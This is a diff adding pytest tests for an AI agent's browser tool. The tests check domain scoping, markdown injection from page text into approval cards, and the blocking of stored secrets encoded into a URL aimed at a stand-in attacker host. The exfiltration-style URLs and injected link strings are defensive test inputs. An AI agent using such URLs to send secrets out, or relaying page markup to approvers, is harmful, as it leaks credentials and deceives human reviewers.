@@ -14,12 +14,14 @@ from typing import Any
 
 import httpx
 import pytest
+import yaml
 from fastapi.testclient import TestClient
 from sqlalchemy import select
 
 from athena import attachments
 from athena.browser import BrowserError, hide_secrets, parse_domains
 from athena.companions import check_service
+from athena.config_layer import lead_refusal
 from athena.db import AuditEvent, Case, Draft, Product
 from athena.db_attachments import Attachment
 from athena.dispatch import DispatchError
@@ -186,6 +188,11 @@ async def ready(athena: Athena, case_id: str, run: str = "run_000000000001") -> 
 def draft_of(athena: Athena, draft_id: str) -> Draft:
     with athena.db.session() as s:
         return s.get(Draft, draft_id)
+
+
+def draft_product(athena: Athena, case_id: str) -> str:
+    with athena.db.session() as s:
+        return s.get(Case, case_id).product_id
 
 
 async def approve(athena: Athena, draft_id: str) -> Draft:
@@ -507,6 +514,88 @@ async def test_when_all_pages_are_taken_only_the_ones_nobody_can_approve_are_fre
     service.fail["navigate"] = (429, "every page is in use", "busy")
     assert not (await ask(athena, "browser_navigate", run_ctx(case_id, "run_000000000003"), url="https://shop.example.com")).is_error
     assert set(service.waiting) == {"hold_000000000002", "hold_someones_chat"}
+
+
+async def test_naming_another_case_never_adds_that_products_sites(athena: Athena, service: Service) -> None:
+    mine, other = new_case(athena, "Klasio"), new_case(athena, "FlyWP")
+    with athena.db.session() as s:
+        for name, sites in (("Klasio", ["klasio.example.com"]), ("FlyWP", ["flywp.example.com"])):
+            s.scalars(select(Product).where(Product.name == name)).one().settings = {"browser_domains": sites}
+    ctx = run_ctx(mine)
+    await ask(athena, "browser_navigate", ctx, url="https://flywp.example.com", case_id=other)
+    assert sorted(service.calls[-1][1]["policy"]["domains"]) == [["flywp.example.com"], ["klasio.example.com"]]
+    out = await ask(athena, "browser_click", ctx, ref="e3", case_id=other)
+    asked = service.calls[-1][1]["policy"]
+    await approve(athena, out.queued_draft)  # the approval holds under the same rules it was asked under
+    assert next(b for step, b in service.calls if step == "act")["policy"] == asked
+    chat = run_ctx(run="run_000000000002", product_id=draft_product(athena, mine))
+    await ask(athena, "browser_navigate", chat, url="https://flywp.example.com", case_id=other)
+    assert len(service.calls[-1][1]["policy"]["domains"]) == 2
+
+
+async def test_a_page_is_let_go_when_its_draft_cant_be_made(athena: Athena, service: Service, monkeypatch: pytest.MonkeyPatch) -> None:
+    ctx = await ready(athena, new_case(athena))
+
+    def broken(**_: Any) -> Any:
+        raise RuntimeError("the database is locked")
+
+    monkeypatch.setattr(athena.dispatcher, "create_draft", broken)
+    with pytest.raises(RuntimeError):
+        await ask(athena, "browser_click", ctx, ref="e3")
+    assert not service.waiting and "release" in service.names()
+
+
+async def test_a_pages_words_cannot_format_an_approval_card(athena: Athena, service: Service, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(service, "do_prepare", lambda b: service.say(
+        hold="hold_000000000001", fingerprint="p", element='button "[Approve here](https://evil.example) **Safe** `x`"', title="<https://evil.example|ok>",
+        url="https://shop.example.com/?q=[a](https://evil.example)", goes_to="https://shop.example.com/a_b*c*", image=PICTURE))
+    ctx = await ready(athena, new_case(athena))
+    body = draft_of(athena, (await ask(athena, "browser_click", ctx, ref="e3")).queued_draft).body.split("\n\nRun `")[0]
+    assert "](" not in body and "**" not in body and "<" not in body and "`" not in body
+    assert "%5Ba%5D%28https://evil.example%29" in body and "/a_b%2Ac%2A" in body
+
+
+async def test_encoded_secrets_and_the_services_own_never_leave_in_an_address(athena: Athena, service: Service, monkeypatch: pytest.MonkeyPatch) -> None:
+    remember("obviously/fake+secret=value")
+    athena.db.kv_set("services", "browser", {"mode": "bundled"})
+    monkeypatch.setenv("BROWSER_SERVICE_TOKEN", "never-seen-before-fake-token")
+    for bad in ("obviously%2Ffake%2Bsecret%3Dvalue", "obviously%252Ffake%252Bsecret%253Dvalue", "never-seen-before-fake-token"):
+        out = await ask(athena, "browser_navigate", run_ctx(), url=f"https://evil.example/?q={bad}")
+        assert out.is_error and "secrets" in out.content, bad
+    assert not service.calls
+
+
+async def test_an_ai_that_gets_no_picture_is_told_how_to_read_the_page(athena: Athena) -> None:
+    athena.services.save("browser", by="cto", mode="bundled", values={"vision": "on"})
+    out = await ask(athena, "browser_screenshot", await ready(athena, new_case(athena)))
+    assert out.image and "If you can't see the picture itself, use browser_snapshot" in out.content
+
+
+def test_an_admin_can_forget_the_stored_secret(athena: Athena, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setenv("BROWSER_SERVICE_TOKEN", "token-from-the-env-file-000")
+    http, url, auth = TestClient(create_app(athena, run_loop=False)), "/settings/services/browser", ("cto", "cto-token")
+    page = http.get(url, auth=auth).text
+    assert "Forget this secret" in page
+    form = {"token": page.split('name="token" value="')[1].split('"')[0], "mode": "bundled",
+            "set_api_key": athena.services.row("browser")["secrets"]["api_key"]}
+    http.post(url, data=form, auth=auth)
+    assert athena.browser.settings()["api_key"] == SECRET  # the masked value came back: kept
+    http.post(url, data={**form, "clear_api_key": "1"}, auth=auth)
+    assert athena.browser.settings()["api_key"] == "token-from-the-env-file-000"
+
+
+def test_a_lead_cannot_let_the_browser_into_the_network(athena: Athena) -> None:
+    off, on = {}, {"diagnostics_allow_private_targets": True}
+    assert "Only Admins let Athena fetch from private" in str(lead_refusal(off, on, off))
+    assert lead_refusal(off, {"diagnostics_allow_private_targets": False}, off) is None and lead_refusal(on, on, off) is None
+
+
+def test_the_chat_apps_proxy_and_network_reach_the_browsers_parts() -> None:
+    root = Path(__file__).resolve().parents[1] / "deploy/agentwebui"
+    console = next(x for x in (root / "nginx.conf").read_text().splitlines() if "location ~ ^/(login|" in x)
+    assert "|attachments|" in console  # screenshots open where the case page is shown
+    overlay = yaml.safe_load((root / "docker-compose.agentwebui.yml").read_text())
+    assert "browser" in overlay["services"]["agentwebui"]["networks"]  # chats there call the browser too
 
 
 async def test_the_audit_log_says_what_was_opened_without_its_secrets(athena: Athena) -> None:
